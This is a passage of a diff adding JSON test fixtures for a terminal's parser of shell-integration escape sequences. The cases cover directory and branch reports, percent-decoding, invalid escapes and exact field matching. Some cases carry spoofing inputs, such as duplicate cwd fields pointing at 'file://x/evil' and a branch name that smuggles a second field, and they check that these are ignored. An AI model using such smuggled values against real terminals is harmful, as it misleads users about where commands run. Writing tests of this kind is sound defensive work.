+   "bytes": "\u001b]133;G;main;cwd=file://web1/a%20b%3Bc%25d%23e%3Ff/%C3%A9%E6%97%A5%E6%9C%AC/%09%1b%7F%41;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web%201/%2Fp%2F..;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/caf\u00c3\u00a9 au lait;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;main;cwd=file://web1/a%20b%3Bc%25d%23e%3Ff/%C3%A9%E6%97%A5%E6%9C%AC/%09%1b%7F%41;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web%201/%2Fp%2F..;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/caf\u00e9 au lait;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 124,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/a b;c%d#e?f/\u00e9\u65e5\u672c/\t\u001b\u007fA",
+      "verified": true
+     }
+    },
+    {
+     "at": 124,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 201,
+     "event": {
+      "kind": "cwd",
+      "host": "web 1",
+      "path": "//p/..",
+      "verified": true
+     }
+    },
+    {
+     "at": 201,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 279,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/caf\u00e9 au lait",
+      "verified": true
+     }
+    },
+    {
+     "at": 279,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "directory_with_invalid_percent_escapes",
+   "note": "A percent sign that two hex digits do not follow stays as it is. Escapes that are not UTF-8 become U+FFFD.",
+   "keyed": true,
+   "bytes": "\u001b]133;G;main;cwd=file://web1/%zz/%4/%g0/100%;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/%FF/%C3/%E2%82x;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/%;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/%4;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;main;cwd=file://web1/%zz/%4/%g0/100%;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/%FF/%C3/%E2%82x;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/%;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/%4;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 80,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/%zz/%4/%g0/100%",
+      "verified": true
+     }
+    },
+    {
+     "at": 80,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 160,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/\ufffd/\ufffd/\ufffdx",
+      "verified": true
+     }
+    },
+    {
+     "at": 160,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 226,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/%",
+      "verified": true
+     }
+    },
+    {
+     "at": 226,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 293,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/%4",
+      "verified": true
+     }
+    },
+    {
+     "at": 293,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "escapes_are_decoded_once",
+   "note": "A name with a percent sign in it stays what it is: `%2541` is the text `%41`, and a directory called `%2e%2e` is not `..`.",
+   "keyed": true,
+   "bytes": "\u001b]7;file://web%2531/srv/%252e%252e\u0007\u001b]133;G;fix%252F1;cwd=file://web%2531/srv/100%25/%252e%252e;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;C;cmdline_url=echo %2541;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "7;file://web%2531/srv/%252e%252e",
+    "133;G;fix%252F1;cwd=file://web%2531/srv/100%25/%252e%252e;k=000102030405060708090a0b0c0d0e0f",
+    "133;C;cmdline_url=echo %2541;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 35,
+     "event": {
+      "kind": "cwd",
+      "host": "web%31",
+      "path": "/srv/%2e%2e",
+      "verified": false
+     }
+    },
+    {
+     "at": 130,
+     "event": {
+      "kind": "cwd",
+      "host": "web%31",
+      "path": "/srv/100%/%2e%2e",
+      "verified": true
+     }
+    },
+    {
+     "at": 130,
+     "event": {
+      "kind": "branch",
+      "name": "fix%2F1",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 196,
+     "event": {
+      "kind": "block",
+      "phase": "outputStart",
+      "exit_code": null,
+      "command": {
+       "text": "echo %41",
+       "truncated": false,
+       "partial": false,
+       "late": false
+      },
+      "integration": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "directory_longer_than_a_path_can_be",
+   "note": "No system has a path this long. It is reported as sent; whoever uses it finds that it does not exist.",
+   "keyed": true,
+   "bytes": "\u001b]133;G;main;cwd=file://web1/pppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppp;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;main;cwd=file://web1/pppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppp;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 5065,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/pppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppppp",
+      "verified": true
+     }
+    },
+    {
+     "at": 5065,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "directory_field_is_exact",
+   "note": "A value that is no file URL with a path gives the branch alone, and so does a field with any other name.",
+   "keyed": true,
+   "bytes": "\u001b]133;G;main;cwd;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file:/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=FILE://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd= file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=kitty-shell-cwd://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main; cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;CWD=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;xcwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd:file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd%3Dfile://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;main;cwd;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file:/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=FILE://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd= file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=kitty-shell-cwd://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main; cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;CWD=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;xcwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd:file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd%3Dfile://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;file://web1/home/me;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 52,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 105,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 166,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 230,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 296,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 368,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 441,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 524,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 597,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 669,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 742,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 814,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 888,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 956,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "directory_field_twice",
+   "note": "The hook sends one. Two can only come from bytes of another program inside the mark, and nothing tells them apart.",
+   "keyed": true,
+   "bytes": "\u001b]133;G;main;cwd=file://web1/home;cwd=file://x/evil;z=/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/home/me;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/home/me;cwd=;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;main;cwd=file://web1/home;cwd=file://x/evil;z=/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me;cwd=;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 93,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 183,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 279,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 356,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 428,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me",
+      "verified": true
+     }
+    },
+    {
+     "at": 428,
+     "event": {
+      "kind": "branch",
+      "name": "main",
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "first_field_of_a_branch_mark_is_the_name",
+   "note": "A branch is called what .git/HEAD says, so its name can look like a directory field. It is never read as one.",
+   "keyed": true,
+   "bytes": "\u001b]133;G;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;cwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;main%3Bcwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f\u0007\u001b]133;G;k=000102030405060708090a0b0c0d0e0f\u0007",
+   "dispatch": [
+    "133;G;cwd=file://x/evil;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;cwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;main%3Bcwd=file://x/evil;cwd=file://web1/home/me;k=000102030405060708090a0b0c0d0e0f",
+    "133;G;k=000102030405060708090a0b0c0d0e0f"
+   ],
+   "events": [
+    {
+     "at": 61,
+     "event": {
+      "kind": "branch",
+      "name": "cwd=file://x/evil",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 146,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me",
+      "verified": true
+     }
+    },
+    {
+     "at": 146,
+     "event": {
+      "kind": "branch",
+      "name": "cwd=file://x/evil",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 238,
+     "event": {
+      "kind": "cwd",
+      "host": "web1",
+      "path": "/home/me",
+      "verified": true
+     }
+    },
+    {
+     "at": 238,
+     "event": {
+      "kind": "branch",
+      "name": "main;cwd=file://x/evil",
+      "detached": false,
+      "verified": true
+     }
+    },
+    {
+     "at": 281,
+     "event": {
+      "kind": "branch",
+      "name": null,
+      "detached": false,
+      "verified": true
+     }
+    }
+   ]
+  },
+  {
+   "name": "directory_field_in_other_marks",
+   "note": "Only a branch mark has this field.",
+   "keyed": true,
